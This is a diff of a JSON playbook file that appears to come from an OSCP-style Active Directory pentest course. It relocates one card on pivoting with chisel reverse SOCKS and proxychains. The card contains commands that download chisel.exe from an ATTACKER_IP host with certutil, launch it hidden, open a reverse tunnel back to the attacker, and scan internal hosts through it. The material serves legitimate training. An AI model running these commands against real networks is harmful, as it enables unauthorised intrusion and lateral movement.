@@ -21449,131 +21449,6 @@
   "leadsFrom": "v10-ref-credtrail-dump"
  },
  {
-  "id": "v3-ad-9",
-  "phase": "AD Set: 4 Pivot",
-  "title": "Chisel — SOCKS fallback",
-  "description": "If Ligolo isn't available, use chisel or SSH tunnels.",
-  "commands": [
-   {
-    "cmd": "~/evil/chisel server -p 8000 --reverse",
-    "explanation": "Chisel server on Kali in reverse mode, so the target connects out to you rather than the other way round. chisel is not on PATH here: the Linux binary is ~/evil/chisel and the matching chisel.exe sits beside it (client and server versions must match or the handshake fails silently)",
-    "env": "kali"
-   },
-   {
-    "cmd": "./chisel client ATTACKER_IP:8000 R:socks",
-    "explanation": "Chisel client on a LINUX target, reverse SOCKS back through the connection. It opens socks5 on KALI 127.0.0.1:1080 (chisel prints \"Listening on 127.0.0.1:1080\" on the server side)"
-   },
-   {
-    "cmd": "",
-    "step": true,
-    "explanation": "Set /etc/proxychains4.conf to socks5 127.0.0.1 1080, then test with proxychains4 - full details on the Proxychains configuration card",
-    "links": [
-     [
-      "v3-ref-3b",
-      "Proxychains configuration"
-     ]
-    ]
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – AD Methodology",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
-   },
-   {
-    "label": "The Hacker Recipes",
-    "url": "https://www.thehacker.recipes/ad/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "chisel",
-    "url": "https://github.com/jpillora/chisel"
-   },
-   {
-    "label": "sshuttle",
-    "url": "https://github.com/sshuttle/sshuttle"
-   },
-   {
-    "label": "proxychains-ng",
-    "url": "https://github.com/rofl0r/proxychains-ng"
-   }
-  ],
-  "guides": [
-   {
-    "label": "Pivoting OSCP: Chisel & Proxychains",
-    "url": "https://yevhsec1.medium.com/pivoting-oscp-chisel-proxychains-d901dd50d40"
-   },
-   {
-    "label": "Chisel: Pivoting into Subnetworks",
-    "url": "https://medium.com/@tamarisk/chisel-pivoting-techniques-moving-into-subnetworks-aee02e4598cd"
-   },
-   {
-    "label": "A Detailed Guide on Chisel",
-    "url": "https://www.hackingarticles.in/a-detailed-guide-on-chisel/"
-   },
-   {
-    "label": "Comprehensive Guide on SSH Tunneling",
-    "url": "https://www.hackingarticles.in/comprehensive-guide-on-ssh-tunneling/"
-   }
-  ],
-  "kind": "check",
-  "objective": "Get traffic into an internal subnet with a SOCKS proxy or a port forward, when a routed tunnel is not available.",
-  "env": "either",
-  "prereqs": [
-   {
-    "text": "Access on a host that reaches both networks",
-    "need": "shell"
-   },
-   {
-    "text": "A chisel binary for the target's OS and architecture, transferred to it - or SSH credentials, for the ssh variants",
-    "need": "cred"
-   }
-  ],
-  "expected": "The chisel server prints a listening line and then a session-opened line when the client connects, including the local port it opened for the SOCKS proxy. proxychains4 prefixes every connection with a bracketed proxy-chains line showing OK or denied per socket, so you can see whether traffic is going through the proxy at all.",
-  "interpretation": "One mismatch accounts for most of the lost time here: chisel's reverse SOCKS listener comes up on 127.0.0.1:1080 by default, while the shipped /etc/proxychains4.conf points at 127.0.0.1:9050 for Tor. Read the port chisel prints and edit the config, or every connection will be refused with a perfectly working tunnel. A SOCKS proxy carries TCP only - no ICMP and no raw packets - so ping will never work through it and nmap must be run as -sT -Pn or it reports nonsense that looks like a result. Anything that opens raw sockets or resolves names itself behaves oddly through proxychains, so prefer IP addresses over hostnames. Choose the shape to match the need: a dynamic proxy for broad enumeration, a local forward when you want exactly one service and no proxychains at all, and sshuttle when you want something that behaves like routing. Everything through a proxy is slow, so scan short port lists rather than full ranges, and expect timeouts to be the dominant cost. If the tunnel is up and a targeted scan through it finds no additional hosts, that is a genuine result about the second subnet rather than a tunnel fault.\n\nTwo practical notes from the course. Through a SOCKS proxy nmap must be -sT -Pn, and lowering tcp_read_time_out and tcp_connect_time_out in /etc/proxychains4.conf is what makes those scans finish in reasonable time. On a Windows pivot, check ssh.exe -V before uploading anything: Windows has shipped an OpenSSH client since 1803, and it does -L and -D like any other.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Internal hosts reachable through the tunnel - record the proxy port and work the new subnet. Record it in Evidence.",
-    "next": "v4-ad-12-services"
-   },
-   {
-    "set": "done_none",
-    "when": "Tunnel up and a scan through it shows nothing additional - the second network is empty or heavily filtered, record it."
-   },
-   {
-    "set": "review",
-    "when": "Tunnel up but proxychains reports denied on everything - check the SOCKS port against the config before changing anything else."
-   },
-   {
-    "set": "blocked",
-    "when": "Cannot transfer or run chisel and have no SSH credential on the pivot - find another pivot or another route."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "cmd /c \"certutil -urlcache -split -f http://ATTACKER_IP:8081/chisel.exe %TEMP%\\chisel.exe\"",
-    "explanation": "[WIN] Chisel client on a Windows target: pull chisel.exe from ~/evil (cd ~/evil && python3 -m http.server 8081). evil-winrm: upload chisel.exe %TEMP%/chisel.exe · RDP: copy \\\\tsclient\\evil\\chisel.exe %TEMP%\\"
-   },
-   {
-    "cmd": "cmd /c \"start /b %TEMP%\\chisel.exe client ATTACKER_IP:8000 R:socks\"",
-    "explanation": "[WIN] Same reverse SOCKS from Windows. start /b on a cmd rev shell so the client does not take your prompt; from PowerShell use Start-Process -WindowStyle Hidden"
-   },
-   {
-    "cmd": "proxychains4 -q nmap -sT -Pn --top-ports 100 '<INTERNAL_IP>'",
-    "explanation": "Scan the internal host through the SOCKS tunnel: TCP connect only (-sT), no ping (-Pn), no SYN - SOCKS carries full TCP connections and nothing else. -q quiets the proxychains lines",
-    "env": "kali"
-   }
-  ],
-  "conditional": {
-   "when": "ligolo is unavailable or will not run, or the pivot is a Linux host whose SSH you can authenticate to"
-  },
-  "install": "chisel is not an installed package on this Kali: ~/evil/chisel (Linux, v1.10.1) and ~/evil/chisel.exe (Windows) are staged and match. Client and server versions must match. Ligolo-ng is installed and is the mentors' tool - use it first.",
-  "priority": 30,
-  "seeAlso": null
- },
- {
   "id": "v4-ad-12-services",
   "phase": "AD Set: 5 Find next host",
   "env": "kali",
@@ -27632,6 +27507,131 @@
   ],
   "seeAlso": null,
   "priority": 20
+ },
+ {
+  "id": "v3-ad-9",
+  "phase": "AD Set: 4 Pivot",
+  "title": "Chisel — SOCKS fallback",
+  "description": "If Ligolo isn't available, use chisel or SSH tunnels.",
+  "commands": [
+   {
+    "cmd": "~/evil/chisel server -p 8000 --reverse",
+    "explanation": "Chisel server on Kali in reverse mode, so the target connects out to you rather than the other way round. chisel is not on PATH here: the Linux binary is ~/evil/chisel and the matching chisel.exe sits beside it (client and server versions must match or the handshake fails silently)",
+    "env": "kali"
+   },
+   {
+    "cmd": "./chisel client ATTACKER_IP:8000 R:socks",
+    "explanation": "Chisel client on a LINUX target, reverse SOCKS back through the connection. It opens socks5 on KALI 127.0.0.1:1080 (chisel prints \"Listening on 127.0.0.1:1080\" on the server side)"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Set /etc/proxychains4.conf to socks5 127.0.0.1 1080, then test with proxychains4 - full details on the Proxychains configuration card",
+    "links": [
+     [
+      "v3-ref-3b",
+      "Proxychains configuration"
+     ]
+    ]
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "chisel",
+    "url": "https://github.com/jpillora/chisel"
+   },
+   {
+    "label": "sshuttle",
+    "url": "https://github.com/sshuttle/sshuttle"
+   },
+   {
+    "label": "proxychains-ng",
+    "url": "https://github.com/rofl0r/proxychains-ng"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Pivoting OSCP: Chisel & Proxychains",
+    "url": "https://yevhsec1.medium.com/pivoting-oscp-chisel-proxychains-d901dd50d40"
+   },
+   {
+    "label": "Chisel: Pivoting into Subnetworks",
+    "url": "https://medium.com/@tamarisk/chisel-pivoting-techniques-moving-into-subnetworks-aee02e4598cd"
+   },
+   {
+    "label": "A Detailed Guide on Chisel",
+    "url": "https://www.hackingarticles.in/a-detailed-guide-on-chisel/"
+   },
+   {
+    "label": "Comprehensive Guide on SSH Tunneling",
+    "url": "https://www.hackingarticles.in/comprehensive-guide-on-ssh-tunneling/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Get traffic into an internal subnet with a SOCKS proxy or a port forward, when a routed tunnel is not available.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "Access on a host that reaches both networks",
+    "need": "shell"
+   },
+   {
+    "text": "A chisel binary for the target's OS and architecture, transferred to it - or SSH credentials, for the ssh variants",
+    "need": "cred"
+   }
+  ],
+  "expected": "The chisel server prints a listening line and then a session-opened line when the client connects, including the local port it opened for the SOCKS proxy. proxychains4 prefixes every connection with a bracketed proxy-chains line showing OK or denied per socket, so you can see whether traffic is going through the proxy at all.",
+  "interpretation": "One mismatch accounts for most of the lost time here: chisel's reverse SOCKS listener comes up on 127.0.0.1:1080 by default, while the shipped /etc/proxychains4.conf points at 127.0.0.1:9050 for Tor. Read the port chisel prints and edit the config, or every connection will be refused with a perfectly working tunnel. A SOCKS proxy carries TCP only - no ICMP and no raw packets - so ping will never work through it and nmap must be run as -sT -Pn or it reports nonsense that looks like a result. Anything that opens raw sockets or resolves names itself behaves oddly through proxychains, so prefer IP addresses over hostnames. Choose the shape to match the need: a dynamic proxy for broad enumeration, a local forward when you want exactly one service and no proxychains at all, and sshuttle when you want something that behaves like routing. Everything through a proxy is slow, so scan short port lists rather than full ranges, and expect timeouts to be the dominant cost. If the tunnel is up and a targeted scan through it finds no additional hosts, that is a genuine result about the second subnet rather than a tunnel fault.\n\nTwo practical notes from the course. Through a SOCKS proxy nmap must be -sT -Pn, and lowering tcp_read_time_out and tcp_connect_time_out in /etc/proxychains4.conf is what makes those scans finish in reasonable time. On a Windows pivot, check ssh.exe -V before uploading anything: Windows has shipped an OpenSSH client since 1803, and it does -L and -D like any other.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Internal hosts reachable through the tunnel - record the proxy port and work the new subnet. Record it in Evidence.",
+    "next": "v4-ad-12-services"
+   },
+   {
+    "set": "done_none",
+    "when": "Tunnel up and a scan through it shows nothing additional - the second network is empty or heavily filtered, record it."
+   },
+   {
+    "set": "review",
+    "when": "Tunnel up but proxychains reports denied on everything - check the SOCKS port against the config before changing anything else."
+   },
+   {
+    "set": "blocked",
+    "when": "Cannot transfer or run chisel and have no SSH credential on the pivot - find another pivot or another route."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "cmd /c \"certutil -urlcache -split -f http://ATTACKER_IP:8081/chisel.exe %TEMP%\\chisel.exe\"",
+    "explanation": "[WIN] Chisel client on a Windows target: pull chisel.exe from ~/evil (cd ~/evil && python3 -m http.server 8081). evil-winrm: upload chisel.exe %TEMP%/chisel.exe · RDP: copy \\\\tsclient\\evil\\chisel.exe %TEMP%\\"
+   },
+   {
+    "cmd": "cmd /c \"start /b %TEMP%\\chisel.exe client ATTACKER_IP:8000 R:socks\"",
+    "explanation": "[WIN] Same reverse SOCKS from Windows. start /b on a cmd rev shell so the client does not take your prompt; from PowerShell use Start-Process -WindowStyle Hidden"
+   },
+   {
+    "cmd": "proxychains4 -q nmap -sT -Pn --top-ports 100 '<INTERNAL_IP>'",
+    "explanation": "Scan the internal host through the SOCKS tunnel: TCP connect only (-sT), no ping (-Pn), no SYN - SOCKS carries full TCP connections and nothing else. -q quiets the proxychains lines",
+    "env": "kali"
+   }
+  ],
+  "conditional": {
+   "when": "ligolo is unavailable or will not run, or the pivot is a Linux host whose SSH you can authenticate to"
+  },
+  "install": "chisel is not an installed package on this Kali: ~/evil/chisel (Linux, v1.10.1) and ~/evil/chisel.exe (Windows) are staged and match. Client and server versions must match. Ligolo-ng is installed and is the mentors' tool - use it first.",
+  "priority": 30,
+  "seeAlso": null
  },
  {
   "id": "v3-ade-0",
